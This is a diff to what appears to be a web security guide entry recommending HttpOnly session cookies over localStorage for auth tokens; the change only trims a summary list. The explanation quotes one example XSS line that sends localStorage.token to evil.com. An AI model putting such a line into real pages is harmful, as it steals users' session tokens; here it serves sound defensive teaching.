@@ -41,7 +41,7 @@ registerGuide("auth-token-storage", {
     "**Avoid for secrets:** **`localStorage` / `sessionStorage`** (any XSS or rogue npm script exfiltrates tokens silently!)",
     "**Always pair with:** **strict CSP**, **output escaping**, **short lifetimes**, **instant logout revocation**!"
   ],
-  who: ["BFF (`HttpOnly`) #1", "Memory + cookie #2", "No `localStorage`!", "CSRF is solvable", "Revocable opaque ID"],
+  who: ["BFF + `HttpOnly`", "Memory + cookie", "No `localStorage`", "Short-lived + revocable"],
   read: "**Prefer `HttpOnly; Secure; SameSite=Lax` opaque session cookies (BFF)** — CSRF is easy to solve cleanly; **exfiltrated tokens from `localStorage` are devastating!**",
   explain: [
     "Compare the real-world **asymmetry between XSS and CSRF**: **CSRF is practically solved** with **`SameSite=Lax` + `Sec-Fetch-Site: same-origin` + `X-CSRF-Token`**. **XSS, however, is much harder to eliminate 100%** (third-party scripts, npm supply chain, rich text, LLM markdown). If you store a JWT or refresh token in **`localStorage` or `sessionStorage`**, *one* single XSS line (`fetch('https://evil.com?t=' + localStorage.token)`) steals it permanently — usable from any country for days!",
